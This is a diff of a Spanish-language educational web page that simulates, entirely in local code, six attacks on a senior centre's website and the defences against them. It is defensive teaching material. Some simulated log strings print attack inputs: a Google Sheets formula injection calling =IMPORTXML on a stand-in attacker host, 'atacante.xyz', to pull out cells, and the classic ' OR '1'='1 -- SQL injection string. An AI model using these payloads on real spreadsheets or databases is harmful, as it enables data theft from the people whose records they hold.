@@ -3,6 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="robots" content="noindex, nofollow">
   <title>Demo 3 Pasos · Ataque y Blindaje · Web del Centro de Mayores Santa Eugenia</title>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; }
@@ -239,8 +240,9 @@
 <body>
   <div class="wrap">
     <div class="hero">
+      <div style="margin-bottom:10px;"><a href="12_HOJA_DE_RUTA_WEB_Y_9_HERRAMIENTAS_GOOGLE.html?v=20261229v2" style="color:#7dd3fc; text-decoration:none; font-weight:800; font-size:0.9rem;">← Volver a la Hoja de Ruta</a></div>
       <h1>🛡️ Demo en 3 Pasos: Ataque y Blindaje de la Web del Centro de Mayores Santa Eugenia</h1>
-      <p>100 % simulado en local (no ataca ninguna web real). Pulsa los 3 pasos para ver cómo afectan <strong>6 ataques reales</strong>, cómo se programan las defensas y cómo la web queda <strong>inmune</strong>.</p>
+      <p>100 % simulado en local (no ataca ninguna web real). Pulsa los 3 pasos para ver cómo afectan <strong>6 ataques reales</strong>, cómo se programan las defensas reales en v2 (<code>05</code>, <code>05B</code> y <code>15_APPS_SCRIPT_CODE.gs</code>) y cómo la web queda <strong>inmune</strong>.</p>
     </div>
 
     <div class="steps">
@@ -262,7 +264,7 @@
           <button class="atk-btn" onclick="attack(3)"><span><strong>3. Fuerza bruta</strong> (clave débil <code>1234</code>)</span><span>▶</span></button>
           <button class="atk-btn" onclick="attack(4)"><span><strong>4. Datos JSON corruptos</strong> (horarios)</span><span>▶</span></button>
           <button class="atk-btn" onclick="attack(5)"><span><strong>5. Saturación / Spam</strong> de avisos</span><span>▶</span></button>
-          <button class="atk-btn" onclick="attack(6)"><span><strong>6. SQL Injection</strong> (<code>' OR '1'='1 --</code>)</span><span>▶</span></button>
+          <button class="atk-btn" onclick="attack(6)"><span><strong>6. Formula Injection en Google Sheet</strong> (<code>=IMPORTXML(...)</code>)</span><span>▶</span></button>
         </div>
         <button class="atk-all" onclick="attackAll()">⚡ Lanzar los 6 ataques seguidos</button>
         <button class="reset-btn" onclick="resetWeb()">🔄 Restaurar pantalla de la web</button>
@@ -296,10 +298,10 @@
               <strong>🔐 Panel de Gestión:</strong> <span id="panelStatus">Cerrado</span>
             </div>
             <div class="site-card" id="cardHours">
-              <strong>🕒 Horario hoy:</strong> <span id="hoursText">Lunes a viernes · 09:30 a 20:00</span>
+              <strong>🕒 Horario hoy:</strong> <span id="hoursText">Lunes a sábado · 09:00 a 20:30</span>
             </div>
             <div class="site-card" id="cardDb">
-              <strong>🗂️ Base de Datos de Socios:</strong> <span id="dbStatus">Protegida · Solo consulta autorizada</span>
+              <strong>📊 Hoja de Entradas (Google Sheet):</strong> <span id="dbStatus">Protegida · Sin datos personales ni fórmulas activas</span>
             </div>
             <div class="spam-overlay" id="spamOverlay">
               🚨 AVISO FALSO ×10 · AVISO FALSO ×10 · AVISO FALSO ×10 · ¡PANTALLA BLOQUEADA POR SPAM!
@@ -312,27 +314,27 @@
     <!-- STEP 2: FIXES -->
     <div class="fixes" id="fixesView">
       <div class="fix-card">
-        <div class="fix-col fix-bad"><h4>❌ 1. XSS (antes)</h4>Usa <code>innerHTML = entrada</code>: cualquier texto con <code>&lt;script&gt;</code> o HTML cambia el diseño de la web.</div>
-        <div class="fix-col fix-good"><h4>✅ 1. Defensa programada</h4>Usar siempre <code>textContent = entrada</code> (o escapar <code>&lt; &gt; &amp; "</code>). El navegador lo pinta como texto inofensivo.</div>
+        <div class="fix-col fix-bad"><h4>❌ 1. XSS (antes)</h4>Usa <code>innerHTML = entrada</code> o atributos inline sin escapar: cualquier texto con <code>&lt;script&gt;</code> altera la web.</div>
+        <div class="fix-col fix-good"><h4>✅ 1. Defensa programada (05 y 05B)</h4>Usar siempre <code>textContent</code> / <code>escapeHtml()</code> y atributos <code>data-id</code> en lugar de concatenar IDs en <code>onclick</code>.</div>
       </div>
       <div class="fix-card">
         <div class="fix-col fix-bad"><h4>❌ 2. Phishing en enlace (antes)</h4>Acepta cualquier URL (<code>http://web-falsa.xyz</code> o <code>javascript:</code>).</div>
-        <div class="fix-col fix-good"><h4>✅ 2. Defensa programada</h4>Lista blanca estricta: solo permitir rutas internas o dominios <code>https://</code> autorizados.</div>
+        <div class="fix-col fix-good"><h4>✅ 2. Defensa programada (05 y 05B)</h4>Validador <code>safeUrl()</code>: solo permite rutas relativas seguras o <code>https://</code>, más <code>rel="noopener noreferrer"</code>.</div>
       </div>
       <div class="fix-card">
-        <div class="fix-col fix-bad"><h4>❌ 3. Fuerza bruta (antes)</h4>Clave sencilla (<code>1234</code>) e intentos ilimitados.</div>
-        <div class="fix-col fix-good"><h4>✅ 3. Defensa programada</h4>Clave larga + <strong>bloqueo automático</strong> tras 3 intentos fallidos (espera temporal).</div>
+        <div class="fix-col fix-bad"><h4>❌ 3. Fuerza bruta (antes)</h4>PIN por defecto escrito en el código e intentos ilimitados.</div>
+        <div class="fix-col fix-good"><h4>✅ 3. Defensa programada (15_APPS_SCRIPT_CODE.gs)</h4><code>PIN_AULA</code> en <code>ScriptProperties</code> (sin default público) + contador <code>badpin_</code> <strong>antes</strong> de validar el PIN (bloqueo temporal tras 20 fallos/hora).</div>
       </div>
       <div class="fix-card">
-        <div class="fix-col fix-bad"><h4>❌ 4. JSON corrupto (antes)</h4>Carga los datos de <code>web_data.json</code> sin comprobar si faltan campos o tipos.</div>
-        <div class="fix-col fix-good"><h4>✅ 4. Defensa programada</h4>Validar esquema (tipo de dato, longitud máxima y campos obligatorios) antes de pintar en pantalla.</div>
+        <div class="fix-col fix-bad"><h4>❌ 4. JSON corrupto (antes)</h4>Carga datos de repositorios externos sin validar campos.</div>
+        <div class="fix-col fix-good"><h4>✅ 4. Defensa programada (entrega.json → web_data.json)</h4>Auditoría previa por el Antigravity Maestro y validación de lista blanca (<code>ALLOWED_SECTIONS</code>) y longitudes máximas.</div>
       </div>
       <div class="fix-card">
-        <div class="fix-col fix-bad"><h4>❌ 5. Spam / Saturación (antes)</h4>Sin tope de envíos: un bucle puede inundar el tablón en 1 segundo.</div>
-        <div class="fix-col fix-good"><h4>✅ 5. Defensa programada</h4><strong>Límite de frecuencia (rate limit)</strong>: máximo 1 envío cada 10 s y rechazo automático de ráfagas.</div>
+        <div class="fix-col fix-bad"><h4>❌ 5. Spam / Saturación (antes)</h4>Sin tope de envíos: un bot puede inundar el formulario en segundos.</div>
+        <div class="fix-col fix-good"><h4>✅ 5. Defensa programada (15 + Code.gs)</h4>Honeypot oculto + tiempo mínimo obligatorio ≥ 3 s + límite horario (<code>CacheService</code> 100/h) + <code>LockService</code>.</div>
       </div>
       <div class="fix-card">
-        <div class="fix-col fix-bad"><h4>❌ 6. SQL Injection (antes)</h4>Pega el texto del usuario directo en la consulta: <code>SELECT * FROM socios WHERE nombre = '' OR '1'='1 --'</code> → vuelca toda la base de datos.</div>
+        <div class="fix-col fix-bad"><h4>❌ 6. Formula Injection en Google Sheets (y SQLi en BBDD futura)</h4>Si una celda empieza por <code>=</code>, <code>+</code>, <code>-</code> o <code>@</code>, la hoja puede ejecutar fórmulas maliciosas al abrirse o exportarse a CSV. <em>(En una futura BBDD oficial se aplica además SQL parametrizado.)</em></div>
         <div class="fix-col fix-good"><h4>✅ 6. Defensa programada</h4><strong>Consultas parametrizadas (Prepared Statements)</strong>: <code>SELECT * FROM socios WHERE nombre = ?</code>. El texto trampa se trata siempre como literal y jamás altera el SQL.</div>
       </div>
       <button class="activate-btn" onclick="activateShields()">🛡️ Activar los 6 blindajes e ir al Paso 3 (Re-Atacar) ➔</button>
@@ -350,7 +352,14 @@
       box.prepend(div);
     }
 
+    let attackTimers = [];
+    function clearAttackTimers() {
+      attackTimers.forEach(t => clearTimeout(t));
+      attackTimers = [];
+    }
+
     function goStep(n) {
+      clearAttackTimers();
       document.getElementById('tab1').classList.toggle('active', n === 1);
       document.getElementById('tab2').classList.toggle('active', n === 2);
       document.getElementById('tab3').classList.toggle('active', n === 3);
@@ -383,6 +392,7 @@
     }
 
     function resetWeb() {
+      clearAttackTimers();
       document.getElementById('siteHead').className = 'site-head';
       document.getElementById('siteTitle').textContent = '🏛️ Centro de Mayores Santa Eugenia · Inicio';
       document.getElementById('cardNews').className = 'site-card';
@@ -395,9 +405,9 @@
       document.getElementById('cardPanel').className = 'site-card';
       document.getElementById('panelStatus').textContent = 'Cerrado';
       document.getElementById('cardHours').className = 'site-card';
-      document.getElementById('hoursText').textContent = 'Lunes a viernes · 09:30 a 20:00';
+      document.getElementById('hoursText').textContent = 'Lunes a sábado · 09:00 a 20:30';
       document.getElementById('cardDb').className = 'site-card';
-      document.getElementById('dbStatus').textContent = 'Protegida · Solo consulta autorizada';
+      document.getElementById('dbStatus').textContent = 'Protegida · Sin datos personales ni fórmulas activas';
       document.getElementById('spamOverlay').className = 'spam-overlay';
     }
 
@@ -409,7 +419,7 @@
           3: '🛑 [3. FUERZA BRUTA BLOQUEADA] Clave débil rechazada · Panel bloqueado tras 3 intentos.',
           4: '🛑 [4. JSON CORRUPTO BLOQUEADO] Validación de esquema impidió sobrescribir horarios.',
           5: '🛑 [5. SPAM BLOQUEADO] Rate limit activo: ráfaga descartada automáticamente.',
-          6: '🛑 [6. SQL INJECTION BLOQUEADO] Prepared Statement: \' OR \'1\'=\'1 -- tratado como texto literal (0 filas expuestas).'
+          6: '🛑 [6. FORMULA INJECTION BLOQUEADA] sanitizeCell() antepone apóstrofo (\') y neutraliza =IMPORTXML(...) en el Google Sheet (y en BBDD futura: Prepared Statements).'
         };
         addLog(msgs[id], 'log-block');
         return;
@@ -441,13 +451,16 @@
         addLog('💥 [5. SPAM EXITOSO] Ráfaga de avisos falsos bloqueando la pantalla.', 'log-hit');
       } else if (id === 6) {
         document.getElementById('cardDb').className = 'site-card bad';
-        document.getElementById('dbStatus').textContent = '🚨 FILTRACIÓN SQL (datos ficticios): Socio_Ejemplo_1 (Tel 600-000-001), Socio_Ejemplo_2 (Tel 600-000-002), Socio_Ejemplo_3 (Tel 600-000-003)…';
-        addLog('💥 [6. SQL INJECTION EXITOSO] WHERE nombre = \'\' OR \'1\'=\'1 -- devolvió toda la tabla de socios.', 'log-hit');
+        document.getElementById('dbStatus').textContent = '🚨 FÓRMULA MALICIOSA EJECUTADA: =IMPORTXML("http://atacante.xyz", ...) extrayendo celdas al abrir el Sheet/CSV.';
+        addLog('💥 [6. FORMULA INJECTION EXITOSA] Sin sanitizeCell(), la celda empezó por "=" y la hoja la ejecutó como fórmula.', 'log-hit');
       }
     }
 
     function attackAll() {
-      [1, 2, 3, 4, 5, 6].forEach((n, idx) => setTimeout(() => attack(n), idx * 280));
+      clearAttackTimers();
+      [1, 2, 3, 4, 5, 6].forEach((n, idx) => {
+        attackTimers.push(setTimeout(() => attack(n), idx * 280));
+      });
     }
   </script>
 </body>
